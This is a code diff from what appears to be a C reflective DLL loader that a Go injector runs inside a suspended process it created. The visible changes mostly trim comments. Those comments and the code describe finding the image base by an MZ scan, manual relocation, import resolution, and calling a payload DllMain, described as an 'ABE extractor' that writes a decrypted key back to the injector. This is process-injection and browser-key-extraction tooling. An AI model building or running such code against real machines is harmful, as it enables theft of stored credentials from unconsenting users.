@@ -23,18 +23,12 @@ typedef struct {
     *(volatile BYTE *)((BYTE *)(scratchBase) + BOOTSTRAP_MARKER_OFFSET) = (BYTE)(step); \
 } while (0)
 
-// noinline is load-bearing: if this gets inlined into Bootstrap,
-// __builtin_return_address(0) returns the thread stub (ntdll) instead
-// of an address inside our payload — the backward MZ scan would then
-// walk the wrong module and crash.
+// get_caller_ip stays noinline: inlined into Bootstrap it would return an ntdll address, and the MZ scan would crash.
 static __attribute__((noinline)) ULONG_PTR get_caller_ip(void)
 {
     return (ULONG_PTR)__builtin_return_address(0);
 }
 
-// locate_own_image_base walks backwards from the return IP of the calling
-// frame until it hits a valid MZ/PE header. Must not be inlined (see
-// get_caller_ip above).
 static ULONG_PTR locate_own_image_base(void)
 {
     ULONG_PTR imageBase = get_caller_ip();
@@ -53,10 +47,7 @@ static ULONG_PTR locate_own_image_base(void)
     return 0;
 }
 
-// read_bootstrap_params pulls the scratch pointer and function pointers from
-// the remote thread parameter block written by the Go injector. The target
-// process is created by us and kept suspended, so passing explicit parameters
-// is clearer than re-discovering imports from the PEB or patching the DOS stub.
+// read_bootstrap_params takes imports from the injector, which created the target, instead of walking the PEB.
 static BOOL read_bootstrap_params(LPVOID lpParameter, resolved_imports *out,
                                   ULONG_PTR *outScratchBase)
 {
@@ -75,10 +66,6 @@ static BOOL read_bootstrap_params(LPVOID lpParameter, resolved_imports *out,
            out->VirtualProtect && out->NtFlushInstructionCache;
 }
 
-// allocate_and_copy_image reserves a fresh RW region and copies the raw
-// payload bytes (headers + every section) into it. Returns the new base
-// plus a pointer to the NT headers within the new image, or NULL on
-// VirtualAlloc failure.
 static BYTE *allocate_and_copy_image(ULONG_PTR oldBase,
                                       const resolved_imports *imp,
                                       PIMAGE_NT_HEADERS64 *outNewNt)
@@ -113,8 +100,6 @@ static BYTE *allocate_and_copy_image(ULONG_PTR oldBase,
     return newBase;
 }
 
-// apply_base_relocations fixes up 64-bit absolute address references in
-// the copied image if the new base differs from the preferred ImageBase.
 static void apply_base_relocations(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt)
 {
     LONG_PTR delta = (LONG_PTR)newBase - (LONG_PTR)newNt->OptionalHeader.ImageBase;
@@ -146,9 +131,6 @@ static void apply_base_relocations(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt)
     }
 }
 
-// link_iat resolves the Import Address Table for each DLL the payload
-// references, using the LoadLibraryA + GetProcAddress pointers the Go injector
-// passes in the BootstrapParams block.
 static void link_iat(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
                      const resolved_imports *imp)
 {
@@ -189,8 +171,6 @@ static void link_iat(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
     }
 }
 
-// set_section_protections applies final per-section memory protections
-// (.text → RX, .rdata → R, .data → RW) based on IMAGE_SCN_MEM_* flags.
 static void set_section_protections(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
                                      const resolved_imports *imp)
 {
@@ -211,9 +191,7 @@ static void set_section_protections(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
     }
 }
 
-// invoke_dllmain calls the payload's DllMain with DLL_PROCESS_ATTACH.
-// lpReserved carries the standalone scratch base so DllMain (= the ABE
-// extractor entry) can write the decrypted key where the Go injector reads.
+// invoke_dllmain passes the scratch base as lpReserved, the one DllMain argument free to carry it.
 static ULONG_PTR invoke_dllmain(BYTE *newBase, PIMAGE_NT_HEADERS64 newNt,
                                  ULONG_PTR scratchBase)
 {
